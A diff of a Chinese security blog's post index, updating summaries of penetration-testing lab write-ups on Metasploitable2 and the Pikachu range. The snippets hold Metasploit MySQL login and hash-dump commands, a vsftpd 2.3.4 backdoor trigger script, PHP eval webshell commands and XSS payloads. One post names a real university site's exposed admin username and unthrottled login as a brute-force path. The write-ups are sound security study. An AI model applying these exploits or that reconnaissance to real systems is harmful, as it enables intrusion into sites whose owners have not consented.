@@ -4,7 +4,7 @@ window.__POSTS__ = [
     "slug": "2026-12-01-kali-74-mysql-attack",
     "title": "课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍",
     "date": "2026-12-01",
-    "updated": "",
+    "updated": "2026-12-02",
     "category": "渗透测试",
     "tags": [
       "Metasploit",
@@ -12,17 +12,17 @@ window.__POSTS__ = [
       "弱口令",
       "Metasploitable2"
     ],
-    "excerpt": "课本第 7 章 7.4 讲的是「使用 Metasploit 对应用程序的攻击」。手头没有 Kali，我就在 Metasploitable2 的 MySQL 上把同一条攻击路径走了一遍：先验空口令，再拖 mysql.user，最后拿到业务库。",
-    "words": 799,
-    "reading": 2,
+    "excerpt": "课本第 7 章 7.4 讲的是使用 Metasploit 对应用程序的攻击。手头没有 Kali，我就在 Metasploitable2 的 MySQL 上把同一条攻击路径走了一遍：先验空口令，再拖 mysql.user，最后拿到业务库。",
+    "words": 935,
+    "reading": 3,
     "url": "posts/2026-12-01-kali-74-mysql-attack.html",
-    "search": "课本第 7 章是「渗透攻击」，7.4 那一节的标题是「使用 Metasploit 对应用程序的攻击」——对应的是数据库、Web 这类应用层服务，不是打操作系统。 我手头没有 Kali，msf 也没装，所以没照着敲 `msfconsole`。但这一节要讲的东西和工具无关：服务暴露在公网、账号是空的、权限给到了顶。下面用 Metasploitable2 上的 MySQL 把这条路径完整走一遍。 ## 一、先看靶机 Metasploitable2，`192.168.110.129`，MySQL 5.0.51 默认对全网监听 3306，root 账号空口令。这三件事凑在一起，就是课本那节的标准靶子。 连上去第一件事是读握手包，服务端会主动报版本： ```python import socket s = socket.socket(); s.settimeout(4) s.connect(('192.168.110.129', 3306)) print(s.recv(64)[4:24]) ``` ``` b'5.0.51a-3ubuntu' ``` 版本号直接写在握手包里，和 FTP 的 banner 一个道理。 ## 二、课本那条路线 书里用的是 Metasploit 的两个模块，一个验账号，一个拖哈希： ```bash msfconsole use auxiliary/scanner/mysql/mysql_login set RHOSTS 192.168.110.129 set USERNAME root set BLANK_PASSWORDS true run use auxiliary/scanner/mysql/mysql_hashdump set RHOSTS 192.168.110.129 set USERNAME root set PASSWORD \"\" run ``` `mysql_login` 只做一件事：拿字典一个个试。`BLANK_PASSWORDS true` 表示先试空口令——很多靶场和真实的老系统都卡在这一步就进去了。`mysql_hashdump"
+    "search": "实验目的：复现课本 P170 7.4「使用 Metasploit 对应用程序的攻击」所讲的攻击路径。 系统环境：Windows 物理机 + VMware；Metasploitable2 靶机 192.168.110.129，MySQL 5.0.51 默认监听 3306 实验工具：Metasploit（课本路线，本机未装）、Python 3 + pymysql（等价复现） ## 实施细节 1、先看课本那一节讲什么。第 7 章是渗透攻击，7.4 是使用 Metasploit 对应用程序的攻击，对应数据库、Web 这类应用层服务，不是打操作系统。 2、本机没有 Kali，msf 也没装，所以没照着敲 msfconsole。但这一节要讲的东西和工具无关：服务暴露、账号是空的、权限给到顶。下面用靶机的 MySQL 把这条路径完整走一遍。 3、先看靶机。3306 对全网监听，root 账号空口令，这三件事凑在一起就是课本那节的标准靶子。 ```text 3306/tcp open mysql MySQL 5.0.51a-3ubuntu5 ``` 4、连上去第一件事是读握手包，服务端会主动报版本。 ```python import socket s = socket.socket(); s.settimeout(4) s.connect(('192.168.110.129', 3306)) print(s.recv(64)[4:24]) ``` 输出： ```text b'5.0.51a-3ubuntu' ``` 分析：版本号直接写在握手包里，和 FTP 的 banner 一个道理。 5、课本用的两个模块，一个验账号，一个拖哈希。写在这里备查。 ```bash msfconsole use auxiliary/scanner/mysql/mysql_login set RHOSTS 192.168.110.129 set USERNAME root set BLANK_PASSWORDS true run ``` ```bash use auxiliary/scanner/mysql"
   },
   {
     "slug": "2026-11-29-vsftpd-smiley",
     "title": "笑脸漏洞：vsftpd 2.3.4 里那个真的后门",
     "date": "2026-11-29",
-    "updated": "",
+    "updated": "2026-12-02",
     "category": "渗透测试",
     "tags": [
       "vsftpd",
@@ -30,17 +30,17 @@ window.__POSTS__ = [
       "CVE-2011-2523",
       "Metasploitable2"
     ],
-    "excerpt": "用户名里带一个笑脸就能拿到 root，听起来像段子，但这是 2011 年真实发生过的事。Metasploitable2 里正好留着这个版本，我把检测脚本和拿 shell 的过程都跑了一遍。",
-    "words": 707,
+    "excerpt": "FTP 用户名里带一个笑脸就能拿到 root，听起来像段子，但这是 2011 年真实发生过的事。Metasploitable2 里正好留着这个版本，我把检测脚本和拿 shell 的过程跑了一遍。",
+    "words": 720,
     "reading": 2,
     "url": "posts/2026-11-29-vsftpd-smiley.html",
-    "search": "第一次听说这个漏洞的时候我以为是梗：FTP 用户名里带个 `:)`，服务端就会在 6200 端口给你开一个 root shell。 查了才发现是真的，CVE-2011-2523。2011 年 vsftpd 2.3.4 的源码包被人替换过，里面塞了一段代码，判断用户名里有没有 `:)`，有就在 6200 端口 `exec` 一个 shell。 ## 一、靶机环境 Metasploitable2，地址 `192.168.110.129`，上面跑的就是 vsftpd 2.3.4。先看 banner： ``` 220 (vsFTPd 2.3.4) ``` 版本号直接写在 banner 上，这类「服务主动报版本」的习惯，对防守方来说等于把弱点贴门口。 ## 二、检测脚本 ```python import socket, sys, time HOST = sys.argv[1] s = socket.create_connection((HOST, 21), timeout=5) banner = s.recv(1024).decode('utf-8', 'ignore').strip() print('banner:', banner) if 'vsftpd 2.3.4' not in banner.lower(): sys.exit('不是这个版本') s.sendall(b'USER test:)\\r\\n') # 笑脸就在这里 time.sleep(0.5) s.sendall(b'PASS test\\r\\n') time.sleep(2) shell = socket.create_connection((HOST, 6200), timeout=5) shell.sendall(b'id\\n') time.sleep(0.6) print(shell.recv(4096).decode('utf-8', 'ignore')) ``` 逻辑只有四步：读 banner 认版本、发带笑脸的用户名、等两秒、连 6200。 ## 三、跑出来的结果 ``` [1] 连接 192.16"
+    "search": "实验目的：复现 vsftpd 2.3.4 的笑脸后门（CVE-2011-2523），写一个检测脚本，验证能否直接拿到 root。 系统环境：Windows 物理机 + VMware；Metasploitable2 靶机 192.168.110.129，上面跑 vsftpd 2.3.4 实验工具：Python 3（socket）、Metasploitable2 ## 实施细节 1、先说背景。2011 年 vsftpd 2.3.4 的源码包被人替换过，里面塞了一段代码，判断用户名或口令里有没有 :) ，有就在 6200 端口 exec 一个 shell。 2、先看 banner，确认版本。 ```text 220 (vsFTPd 2.3.4) ``` 分析：版本号直接写在 banner 上。这种服务主动报版本的习惯，对防守方等于把弱点贴在门口。 3、写检测脚本。逻辑只有四步：读 banner 认版本、发带笑脸的用户名、等两秒、连 6200。 ```python import socket import sys import time HOST = sys.argv[1] if len(sys.argv) > 1 else '192.168.110.129' s = socket.create_connection((HOST, 21), timeout=5) banner = s.recv(1024).decode('utf-8', 'ignore').strip() print('banner:', banner) if 'vsftpd 2.3.4' not in banner.lower(): sys.exit('不是这个版本') s.sendall(b'USER test:)\\r\\n') s.sendall(b'PASS test\\r\\n') s.close() time.sleep(2) shell = socket.create_connection((HOST, 6200), timeout=5) shell.sendall(b'id\\n') time.slee"
   },
   {
     "slug": "2026-11-28-zoomeye-recon",
-    "title": "ZoomEye 和子域名收集：先有一张资产地图，再谈打哪",
+    "title": "ZoomEye 和子域名收集：先有一张资产地图",
     "date": "2026-11-28",
-    "updated": "",
+    "updated": "2026-12-02",
     "category": "渗透测试",
     "tags": [
       "ZoomEye",
@@ -48,34 +48,34 @@ window.__POSTS__ = [
       "子域名",
       "空间测绘"
     ],
-    "excerpt": "空间测绘工具的价值不是「找到漏洞」，是让你知道这个单位在公网上到底摆了多少东西。这篇用 ZoomEye 查 WordPress 站点，再用一条 API 把学校的子域名捞了一遍，最后看这些数据能推出什么。",
-    "words": 1019,
+    "excerpt": "空间测绘的价值不是直接找漏洞，是让你知道这个单位在公网上到底摆了多少东西。这篇用 ZoomEye 查 WordPress，再用一个被动 DNS 接口把学校的子域名捞了一遍。",
+    "words": 1008,
     "reading": 3,
     "url": "posts/2026-11-28-zoomeye-recon.html",
-    "search": "信息收集里最容易被跳过的一步是「把资产摊开」。拿到一个域名之后，先弄清它下面挂了哪些站、多少 IP、哪些端口对公网开着，后面才知道往哪打。 ## 一、ZoomEye 是什么 ZoomEye（钟馗之眼）是国内的空间测绘平台。它的工作方式和搜索引擎相反：不是你去访问网站，而是它自己全网扫端口、抓 banner、存进数据库，你查的是它的缓存。 所以搜出来的结果是「某个时间点它的扫描器看到了什么」，可能已经过期，也可能被 CDN 挡在后面。但用来做面量统计非常快。 搜索框里输 `wordpress`，返回约 1846 万条，按网站类型筛出来 952 万条。 ![](../assets/img/lab/zoomeye-wordpress.png) 这就是空间测绘的意义：一句话的功夫，全网的 WordPress 站点数量级就摆在眼前了。 ## 二、随手点一个看细节 列表里挑一个，`ws.qau.edu.pk`，443 端口跑着 WordPress。点进去看 banner，两处比较扎眼。 第一处，后台 `/wp-login.php` 对着公网开着，没有验证码，也没有失败锁定。 ![](../assets/img/lab/zoomeye-wplogin.png) 第二处，`/wp-json/wp/v2/users` 这个接口直接把用户列表返回了，JSON 里能读到管理员用户名 `idrees`。WordPress 从 4.7 开始默认允许匿名读这个接口，很多站装完就没管过。 ![](../assets/img/lab/zoomeye-wpjson.png) 这两条单独看都不算漏洞，合起来就是一条完整的路径：先拿到用户名，再去一个不限次数的登录页爆破。真实渗透里这种「拼起来才成立」的发现，比单个高危更有价值。 ## 三、子域名收集：一条命令先拿个初稿 ZoomEye 解决的是「有哪些类型的资产」，子域名解决的是「这个单位自己有哪些入口」。最省事的起手式是第三方被动 DNS 接口： ```bash curl -s \"https://api.hackertarget.com/hostsear"
+    "search": "实验目的：熟悉空间测绘工具和子域名收集的用法，看清一个域名背后的资产分布。 系统环境：Windows 11，浏览器 + curl；目标为公开可查的域名与站点 实验工具：ZoomEye、curl、hackertarget 被动 DNS 接口 ## 实施细节 1、先弄清楚 ZoomEye 是什么。它是国内的空间测绘平台，工作方式和搜索引擎相反，不是你去访问网站，而是它自己全网扫端口、抓 banner 存进数据库，你查的是它的缓存。所以结果可能过期，也可能被 CDN 挡在后面，但用来做面量统计很快。 2、在搜索框输 wordpress。返回约 1846 万条，按网站类型筛出来 952 万条。 ![](../assets/img/lab/zoomeye-wordpress.png) 分析：一句话的功夫，全网 WordPress 站点的数量级就摆在眼前了，这是空间测绘最直接的用途。 3、从列表里挑一个看细节。选的是 ws.qau.edu.pk，443 端口跑着 WordPress。点进去看 banner。 4、第一处问题，后台 /wp-login.php 对着公网开着，没有验证码，也没有失败锁定。 ![](../assets/img/lab/zoomeye-wplogin.png) 5、第二处问题，/wp-json/wp/v2/users 这个接口直接把用户列表返回了，JSON 里能读到管理员用户名 idrees。 ![](../assets/img/lab/zoomeye-wpjson.png) 分析：WordPress 从 4.7 开始默认允许匿名读这个接口，很多站装完就没管过。这两条单独看都不算漏洞，合起来就是一条完整路径：先拿到用户名，再去一个不限次数的登录页爆破。真实渗透里这种拼起来才成立的发现，比单个高危更有用。 6、再看另一头，这个单位自己有哪些入口。子域名最省事的起手式是第三方被动 DNS 接口。 ```bash curl -s \"https://api.hackertarget.com/hostsearch/?q=guet.edu.cn\" ``` 返回是「域名,"
   },
   {
     "slug": "2026-11-27-curl-basics",
     "title": "curl 常用姿势：我平时真会敲的那几条",
     "date": "2026-11-27",
-    "updated": "",
+    "updated": "2026-12-02",
     "category": "渗透测试",
     "tags": [
       "curl",
       "HTTP",
       "命令行"
     ],
-    "excerpt": "curl 参数有几百个，实际用到的没几个。这篇只留我平时真的会敲的那几条，每条都有跑出来的结果，方便下次直接抄。",
-    "words": 498,
-    "reading": 1,
+    "excerpt": "curl 的参数两屏都放不下，真正常用的就那几条。这篇按顺序记一遍我当时敲的命令和原样输出，下次直接抄。",
+    "words": 665,
+    "reading": 2,
     "url": "posts/2026-11-27-curl-basics.html",
-    "search": "curl 的 `--help` 打印出来两屏都放不下，但真正常用的就那几条。下面每一条我都实际跑过，输出原样贴出来。 ## 一、只看响应头 ```bash curl -I https://www.guet.edu.cn ``` ``` HTTP/1.1 403 Forbidden Server: none Date: Wed, 02 Dec 2026 10:23:38 GMT Content-Type: text/html Connection: keep-alive ``` `-I` 发的是 HEAD 请求，只要头部不要正文。这里返回 403 是个典型情况：不少 WAF 直接拒绝 HEAD，看到 403 别以为站点挂了，换成 GET 再看一眼。 ## 二、存成文件，同时把状态码和时间打出来 ```bash curl -o page.html -w \"code=%{http_code} size=%{size_download} time=%{time_total}s\\n\" https://www.guet.edu.cn ``` ``` code=200 size=159616 time=0.057534s ``` `-o` 存盘，`-w` 按格式打统计。`%{http_code}` 看结果，`%{size_download}` 看返回了多少字节，`%{time_total}` 看总耗时——批量测活的时候这三样比正文有用得多。只要状态码不存盘就写 `-o NUL`。 ## 三、发 POST 表单 ```bash curl -X POST -d \"id=1&submit=submit\" http://127.0.0.1:8080/vul/sqli/sqli_id.php ``` ``` hello,vince your email is: hacked@evil.com ``` `-d` 默认就是 POST，`-X POST` 其实可以省。多个 `-d` 会用 `&` 拼接，所以 `-d \"a=1\" -d \"b=2\"` 和 `-d \"a=1&b=2\"` 等价。 ## 四、"
+    "search": "实验目的：把 curl 在渗透测试里最常用的几条命令走一遍，每条都记下真实输出。 系统环境：Windows 11，PowerShell 调用 C:\\Windows\\System32\\curl.exe；本机另有皮卡丘靶场跑在 8080 实验工具：curl 8.x ## 实施细节 1、只看响应头。加 -I 发的是 HEAD 请求，只要头部不要正文。 ```bash curl -I https://www.guet.edu.cn ``` 输出： ```text HTTP/1.1 403 Forbidden Server: none Date: Wed, 02 Dec 2026 10:23:38 GMT Content-Type: text/html Connection: keep-alive ``` 分析：这里返回 403 是个典型情况，不少 WAF 直接拒绝 HEAD。看到 403 别以为站点挂了，换成 GET 再看一眼。 2、存成文件，同时把状态码和耗时打出来。 ```bash curl -o page.html -w \"code=%{http_code} size=%{size_download} time=%{time_total}s\\n\" https://www.guet.edu.cn ``` 输出： ```text code=200 size=159616 time=0.057534s ``` 分析：-o 存盘，-w 按格式打统计。%{http_code} 看结果，%{size_download} 看返回了多少字节，%{time_total} 看总耗时。批量测活的时候这三样比正文有用。只要状态码不存盘就写 -o NUL。 3、发 POST 表单。拿本机皮卡丘的注入页试。 ```bash curl -s -X POST -d \"id=1&submit=submit\" http://127.0.0.1:8080/vul/sqli/sqli_id.php ``` 输出： ```text hello,vince your email is: hacked@evil.co"
   },
   {
     "slug": "2026-11-26-webshell-antsword",
     "title": "一句话木马和蚁剑：拿到上传点之后怎么把权限稳住",
     "date": "2026-11-26",
-    "updated": "",
+    "updated": "2026-12-02",
     "category": "渗透测试",
     "tags": [
       "一句话木马",
@@ -83,17 +83,17 @@ window.__POSTS__ = [
       "文件上传",
       "后渗透"
     ],
-    "excerpt": "文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。",
-    "words": 641,
+    "excerpt": "上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。",
+    "words": 747,
     "reading": 2,
     "url": "posts/2026-11-26-webshell-antsword.html",
-    "search": "上传点打通之后，如果只是弹个 `alert`，说明不了太多问题。把 payload 换成一句话木马，再用客户端接上去，才叫真正拿到了这个目录的读写和执行。 ## 一、一句话木马长什么样 php 的一句话木马核心只有一行： ```php ``` 拆开看三个部分：`$_POST[\"pass\"]` 接收名为 `pass` 的参数，`eval` 把参数内容当 PHP 代码执行，`@` 压掉报错。所以发一个 POST，`pass` 里写什么，服务器就执行什么。 它小到可以塞进图片的注释段、塞进 `Content-Type` 伪装过的文件里，这就是它流行的原因。 ## 二、先手动验证它能不能跑 别急着开客户端，先用 curl 确认木马活着。写成 `php -S` 起的站点根目录下的 `shell.php`： ```bash curl -s -X POST --data \"pass=echo 7*7;\" http://127.0.0.1:8080/shell.php ``` 返回 `49`，说明 PHP 代码被解析执行了。再要一个身份： ```bash curl -s -X POST --data \"pass=system('whoami');\" http://127.0.0.1:8080/shell.php ``` 返回 `phantom\\phantom`，即 Web 服务的运行账号。到这一步，后面所有操作都是锦上添花。 ## 三、用蚁剑接上去 蚁剑（AntSword）是个图形化的 webshell 客户端，把「发 POST、取回显、解析成文件列表」这套活封装成了界面。填 URL、填参数名 `pass`、编码器选默认，双击就连上了。 ![](../assets/img/lab/antsword-filemanager.png) 左侧是目录树，右侧是文件列表，路径框里能直接跳转。上面这一屏就是连上 `shell.php` 之后看到的目标目录，`shell.php` 自己也在列表里。 能做的操作都在右键菜单里：下载、上传、编辑、改权限、改时间戳，还有「在此处打开终端」——那是把命令执行"
+    "search": "实验目的：把文件上传点换成一句话木马，用蚁剑连上去，验证拿到的是目标目录的读写和执行权限。 系统环境：Windows 物理机 + phpStudy（PHP 7.3.4），站点根目录 D:\\phpstudy_pro\\WWW，用内置服务器起在 8080 端口 实验工具：curl、蚁剑（AntSword） ## 实施细节 1、先在站点根目录写一个 shell.php。 ```php ``` 2、拆开看这三部分。$_POST[\"pass\"] 接收名为 pass 的参数，eval 把参数内容当 PHP 代码执行，@ 压掉报错。所以发什么代码，服务器就执行什么。它小到能塞进图片注释段、能塞进伪装过 Content-Type 的文件里，这就是它流行的原因。 3、起站点，先用 curl 确认木马活着，别急着开客户端。 ```bash php -S 0.0.0.0:8080 -t D:\\phpstudy_pro\\WWW ``` ```bash curl -s -X POST --data \"pass=echo 7*7;\" http://127.0.0.1:8080/shell.php ``` 输出： ```text 49 ``` 4、再要一个身份。 ```bash curl -s -X POST --data \"pass=system('whoami');\" http://127.0.0.1:8080/shell.php ``` 输出： ```text phantom\\phantom ``` 分析：这是 PHP 进程的运行账号。到这里命令执行已经确认，后面接客户端只是把操作做得更顺手。 5、打开蚁剑连上去。URL 填 `http://127.0.0.1:8080/shell.php`，密码填 pass，编码器用默认，双击连接。 ![](../assets/img/lab/antsword-filemanager.png) 6、连接成功后的界面。左侧是目录树，右侧是文件列表，上方路径框能直接跳转。列表里能看到 shell.php 自己，说明连的就是这个站点目录。 7、右键菜单里能做的事：下"
   },
   {
     "slug": "2026-11-25-pikachu-walkthrough",
-    "title": "皮卡丘靶场：十二个漏洞的成因、复现和改法",
+    "title": "皮卡丘靶场通关记录：十二个页面，十二行坏代码",
     "date": "2026-11-25",
-    "updated": "",
+    "updated": "2026-12-02",
     "category": "渗透测试",
     "tags": [
       "皮卡丘",
@@ -102,11 +102,11 @@ window.__POSTS__ = [
       "XSS",
       "文件上传"
     ],
-    "excerpt": "皮卡丘把常见的 Web 漏洞各做了一个页面，每个页面都留着可以照抄的坏代码。练完一轮我的感受是：漏洞几乎都出在同一件事上——把用户输入当成了代码或者 SQL 的一部分。",
-    "words": 960,
+    "excerpt": "皮卡丘把常见 Web 漏洞各做了一个页面，页面右边就贴着源码。练完一轮的结论是漏洞几乎都出在同一件事上，把用户输入当成了代码或者 SQL 的一部分。",
+    "words": 1115,
     "reading": 3,
     "url": "posts/2026-11-25-pikachu-walkthrough.html",
-    "search": "皮卡丘（Pikachu）是本机 phpstudy 起的，PHP 7.3 + MySQL 5.7，访问 `http://127.0.0.1:8080`。它和 DVWA 的区别是：每个漏洞页旁边就放着对应的源码，错在哪一眼能看见。 下面按我练的顺序记，每节只留四样东西：原理一句、源码哪里错、怎么打通、怎么改。 ## 一、暴力破解 登录处理没有失败计数，也没有验证码，同一个账号可以无限次试。 ```php // bf_form.php 第 25-37 行 $line_pre = $link->prepare(\"select * from member where username=? and password=?\"); $line_pre->bind_param('ss', $username, $password); if ($line_pre->execute()) { $line_pre->store_result(); if ($line_pre->num_rows > 0) { // 命中就成功，错多少次都无所谓 ``` burpsuite 挂个字典跑，`admin / 123456` 很快就出来。改法有三条一起上：失败五次锁十分钟、加验证码、口令不存明文。 ## 二、反射型 XSS `message` 参数直接拼进 HTML，浏览器把它当标签解析。 ```php $html .= \"who is {$_GET['message']},i don't care!\"; ``` 访问 `/vul/xss/xss_reflected.php?message=...`，脚本立刻执行。 ![](../assets/img/lab/pika-xss-reflected.png) 修复用 `htmlspecialchars($message, ENT_QUOTES, 'UTF-8')` 输出，再加上 `Content-Security-Policy`。 ## 三、存储型 XSS 留言内容入库时原样存，取出来时原样打印，等于把脚本存进了数据库，谁打开留言板谁中招。 ```php $"
+    "search": "实验目的：把 Pikachu 靶场里的 Web 漏洞逐个打通，看清每个漏洞在源码里错在哪一行，以及应该怎么改。 系统环境：Windows 物理机 + phpStudy（PHP 7.3.4、MySQL 5.7.26），靶场地址 `http://127.0.0.1:8080` 实验工具：浏览器、Burp Suite、蚁剑 ## 实施细节 1、进首页看结构。左边菜单按漏洞类型分栏，点进去右边直接贴着这个页面的源码。这点比 DVWA 方便，动手之前能先看清错在哪一行。 2、暴力破解。登录接口没有失败计数，也没有验证码，同一个账号可以一直试。Burp 挂字典跑一会儿就出结果。 源码在 vul/bf/bf_form.php： ```php $line_pre = $link->prepare(\"select * from member where username=? and password=?\"); $line_pre->bind_param('ss', $username, $password); $line_pre->execute(); if ($line_pre->num_rows > 0) { // 命中就算成功，错多少次都不管 ``` 分析：SQL 写的是预处理，本身没问题。缺的是登录失败的处理，所以挡在前面的只有口令强度。 改法三条一起上：失败五次锁十分钟、加验证码、口令用 bcrypt 存。 3、反射型 XSS。message 参数拼进页面，浏览器把它当标签解析。 ```php $html .= \"who is {$_GET['message']},i don't care!\"; ``` 访问 /vul/xss/xss_reflected.php?message=alert(1)，脚本立刻执行。 ![](../assets/img/lab/pika-xss-reflected.png) 改法：输出前过一遍 htmlspecialchars($message, ENT_QUOTES, 'UTF-8')，再补一条 CSP。 4、存储型 XSS。留言入库时原样存，取出"
   },
   {
     "slug": "2026-10-19-qq-traffic-analysis",
